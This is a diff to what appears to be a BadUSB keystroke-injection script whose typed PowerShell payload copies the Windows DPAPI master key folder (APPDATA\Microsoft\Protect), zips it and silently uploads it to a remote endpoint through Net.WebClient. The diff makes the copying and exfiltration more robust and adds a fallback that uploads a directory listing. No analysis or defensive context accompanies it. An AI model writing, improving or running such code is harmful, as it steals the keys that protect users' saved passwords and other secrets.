@@ -14,7 +14,11 @@ STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
 STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
 STRING h{}}else{try{(New-Object
 STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\d';if(Test-Path
-STRING  $o){rm $o -Recurse -Force};mkdir $o|Out-Null;Copy-Item "$env:APPDATA\Microsoft\Protect" $o
-STRING  -Recurse -Force -EA 0;Compress-Archive -Path ($o+'\*') -DestinationPath ($env:TEMP+'\d.zip')
-STRING  -Force;UD $env:TEMP+'\d.zip'"
+STRING  $o){rm $o -Recurse -Force};mkdir
+STRING  $o|Out-Null;$s=$env:APPDATA+'\Microsoft\Protect';Get-ChildItem $s -Recurse -File -EA
+STRING  0|Copy-Item -Destination $o -Force -EA 0;Get-ChildItem $s -Recurse -Directory -EA
+STRING  0|%{Get-ChildItem $_.FullName -File -EA 0|Copy-Item -Destination $o -Force -EA
+STRING  0};$z=$env:TEMP+'\d.zip';if(@(Get-ChildItem $o -File -EA 0).Count -gt 0){Compress-Archive
+STRING  -Path ($o+'\*') -DestinationPath $z -Force}else{Get-ChildItem $s -Recurse -EA
+STRING  0|%{$_.FullName}|Out-File ($z+'.txt')};if(Test-Path $z){UD ($z)}else{UD ($z+'.txt')}"
 ENTER
